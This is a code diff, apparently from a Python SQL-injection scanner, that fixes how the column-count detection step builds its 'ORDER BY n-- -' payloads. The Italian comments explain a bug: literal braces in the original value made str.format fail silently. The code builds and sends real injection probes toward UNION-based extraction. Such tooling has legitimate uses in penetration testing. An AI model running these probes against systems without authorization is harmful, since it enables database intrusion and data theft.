@@ -334,17 +334,21 @@ def _detect_column_count(inject, original_value, baseline_text) -> Optional[int]
         length_diverged = base_len > 0 and abs(_norm_len(resp) - base_len) > 0.20 * base_len
         return bool(dbms or length_diverged)
 
-    for template in (f"{original_value} ORDER BY {{n}}-- -",
-                     f"{original_value}' ORDER BY {{n}}-- -"):
+    # NB: niente str.format — original_value può contenere graffe letterali
+    # (es. valore '{api_key}' da ?key={api_key}), che format interpreterebbe
+    # come campi → KeyError e SQLi silenziosamente fallita (bug live). Si
+    # concatena con f-string su `n`.
+    for prefix in (f"{original_value} ORDER BY ",
+                   f"{original_value}' ORDER BY "):
         # Fast-fail: if ORDER BY way past any real column count does NOT diverge,
         # the sink ignores the injection here — skip the full scan (1 probe, not
         # ~13) so non-injectable params stay cheap.
-        probe_high = template.format(n=_MAX_UNION_COLUMNS + 40)
+        probe_high = f"{prefix}{_MAX_UNION_COLUMNS + 40}-- -"
         if not _diverged(inject(probe_high), probe_high):
             continue
         last_ok = 0
         for n in range(1, _MAX_UNION_COLUMNS + 2):
-            p = template.format(n=n)
+            p = f"{prefix}{n}-- -"
             div = _diverged(inject(p), p)
             if div is None:
                 break
